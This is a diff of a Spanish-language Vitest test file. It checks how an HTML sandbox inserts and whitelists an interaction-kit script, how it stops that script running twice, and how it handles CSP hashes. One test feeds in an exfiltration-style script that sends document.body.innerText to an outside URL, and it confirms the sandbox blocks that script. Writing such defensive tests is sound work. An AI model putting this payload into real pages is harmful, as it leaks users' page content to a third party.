@@ -8,7 +8,7 @@ import { describe, expect, it } from "vitest";
 import { estaElObligatorio, leerEstructura } from "./estructura";
 import { navegaSolo, problemasDeLaPlantilla, revisarHtml, TOPE_DEL_HTML, urlsDelSrcset } from "./revisar-html";
 import { KIT_DE_INTERACCIONES, comoPasarAlKit } from "./kit";
-import { cspDelHtmlSubido, huellaDelScript, htmlParaElMarco, inicioDelDocumento, scriptsDelHtml } from "./aislado";
+import { conElKit, cspDelHtmlSubido, huellaDelScript, htmlParaElMarco, inicioDelDocumento, scriptsDelHtml } from "./aislado";
 import { aprendizajeDeLaPlantilla, compararConLaPlantilla, diferenciaEnPalabras } from "./comparar";
 
 const PLANTILLA = `<!DOCTYPE html><html><head><title>Plantilla</title><style>h2{color:red}</style></head><body>
@@ -275,6 +275,13 @@ describe("la semilla «Diseño de la integración»", () => {
     expect(compararConLaPlantilla(e, e)).toMatchObject({ diferencias: [], faltan: [] });
   });
 
+  it("con el kit adentro (como la entrega leer_plantilla) pasa la revisión y su único script es el kit", () => {
+    const conKit = conElKit(html);
+    expect(revisarHtml(conKit).problemas).toEqual([]);
+    expect(scriptsDelHtml(conKit)).toEqual([KIT_DE_INTERACCIONES]);
+    expect(htmlParaElMarco(conKit).scriptsQueNoCorren).toBe(0);
+  });
+
   it("no trae scripts propios: sus pestañas son del kit (cada data-tab tiene su data-panel)", () => {
     expect(scriptsDelHtml(html)).toEqual([]);
     const tabs = new Set([...html.matchAll(/data-tab="([^"]+)"/g)].map((m) => m[1]));
@@ -300,11 +307,79 @@ describe("el kit de interacciones", () => {
     expect(htmlParaElMarco(`<p>x</p><script>${KIT_DE_INTERACCIONES}</script>`).scriptsQueNoCorren).toBe(0);
   });
 
+  /** Corre el kit en una ventana de mentira y cuenta los oyentes que engancha (sin DOM: solo lo que hace al arrancar). */
+  function correrElKit(ventana: Record<string, unknown>, oyentes: string[]) {
+    const documento = {
+      readyState: "complete",
+      addEventListener: (tipo: string) => oyentes.push(`documento:${tipo}`),
+      querySelectorAll: () => [],
+    };
+    const correr = new Function("window", "document", "location", "addEventListener", KIT_DE_INTERACCIONES);
+    correr(ventana, documento, { hash: "" }, (tipo: string) => oyentes.push(`ventana:${tipo}`));
+  }
+
+  // 9 dic: el kit va también dentro del documento (para la vista previa de Claude) y Nexus inyecta el suyo. Corriendo dos
+  // veces, un data-alternar se prendía y apagaba en el mismo clic.
+  it("corre una sola vez por ventana aunque el documento traiga su copia", () => {
+    const oyentes: string[] = [];
+    const ventana = {};
+    correrElKit(ventana, oyentes);
+    const unaVez = [...oyentes];
+    expect(unaVez).toEqual(["documento:click", "documento:click", "ventana:hashchange"]);
+    correrElKit(ventana, oyentes);
+    expect(oyentes).toEqual(unaVez);
+    // En otra ventana (otro documento), corre.
+    correrElKit({}, oyentes);
+    expect(oyentes.length).toBe(unaVez.length * 2);
+    // Un elemento con id="kitDeNexus" aparece en la ventana, pero no es la marca: no apaga el kit.
+    correrElKit({ kitDeNexus: { tagName: "A" } }, oyentes);
+    expect(oyentes.length).toBe(unaVez.length * 3);
+  });
+
+  it("conElKit pone el kit en el cierre de verdad: con «İ» antes, o con «</body» dentro de un script o un comentario", () => {
+    const etiqueta = `<script data-kit-de-nexus>${KIT_DE_INTERACCIONES}</script>`;
+    // La «İ» pasada a minúsculas son dos letras: buscar en una copia en minúsculas corría el lugar.
+    const conI = "<html><body><p>İİ Istanbul</p></body></html>";
+    expect(conElKit(conI)).toBe(conI.replace("</body>", `${etiqueta}</body>`));
+    // Sin cierre real: el «</body» de un comentario o de un script no cuenta, el kit va al final y el script queda entero.
+    const sinCierre = '<p>x</p><!-- </body> --><script>var s="</body>";</script>';
+    expect(conElKit(sinCierre)).toBe(sinCierre + etiqueta);
+    expect(scriptsDelHtml(conElKit(sinCierre))).toEqual(['var s="</body>";', KIT_DE_INTERACCIONES]);
+  });
+
+  it("el kit marcado pero cambiado no corre, no cuenta como script propio y se avisa aparte", () => {
+    const cambiado = KIT_DE_INTERACCIONES.replace("var d=document;", "var d = document;");
+    const m = htmlParaElMarco(`<p>x</p><script data-kit-de-nexus>${cambiado}</script>`);
+    expect(m).toMatchObject({ scriptsQueNoCorren: 0, textosQueNoCorren: [], kitCambiado: true });
+    // ⛔ La marca no da permiso: la CSP sigue con la huella del kit tal cual, nunca la de la copia cambiada.
+    expect(m.srcDoc).not.toContain(huellaDelScript(cambiado));
+    // Un script cualquiera con la marca tampoco corre.
+    const malo = htmlParaElMarco(`<script data-kit-de-nexus>location='https://x/?'+document.body.innerText</script>`);
+    expect(malo.srcDoc).not.toContain(huellaDelScript("location='https://x/?'+document.body.innerText"));
+    expect(malo.srcDoc).not.toContain("unsafe-inline' 'sha");
+    // El kit tal cual no es «cambiado».
+    expect(htmlParaElMarco(conElKit("<p>x</p>")).kitCambiado).toBe(false);
+  });
+
+  it("conElKit lo escribe una vez antes del </body> (o al final), y Nexus no lo cuenta como script propio", () => {
+    const html = "<!doctype html><html><body><a href='#b' data-tab='b'>B</a><div data-panel='b'>b</div></body></html>";
+    const conKit = conElKit(html);
+    expect(conKit).toBe(html.replace("</body>", `<script data-kit-de-nexus>${KIT_DE_INTERACCIONES}</script></body>`));
+    expect(conElKit(conKit)).toBe(conKit);
+    expect(conElKit("<p>x</p>")).toBe(`<p>x</p><script data-kit-de-nexus>${KIT_DE_INTERACCIONES}</script>`);
+    expect(revisarHtml(conKit).ok).toBe(true);
+    const marco = htmlParaElMarco(conKit);
+    expect(marco.scriptsQueNoCorren).toBe(0);
+    expect(marco.srcDoc).toContain(huellaDelScript(KIT_DE_INTERACCIONES));
+  });
+
   it("dice cómo pasar al kit lo que hacía cada script propio", () => {
     expect(comoPasarAlKit([])).toEqual([]);
     const pestanas = comoPasarAlKit(["function ver(k){for(var x in vistas)vistas[x].hidden=x!==k} ver(location.hash.slice(1))"]);
     expect(pestanas[0]).toContain("data-tab");
     expect(pestanas.at(-1)).toContain("vuelve a subirlo");
+    // Quitar los scripts propios no es quitar el del kit: sin él, la vista previa de Claude se queda sin pestañas.
+    expect(pestanas.at(-1)).toContain("deja tal cual el del kit de Nexus");
     expect(comoPasarAlKit(["b.onclick=function(){p.classList.toggle('abierto')}"])[0]).toContain("data-alternar");
     expect(comoPasarAlKit(["navigator.clipboard.writeText(t)"])[0]).toContain("data-copiar-de");
     expect(comoPasarAlKit(["alert(1)"])[0]).toContain("no lo cubre el kit");
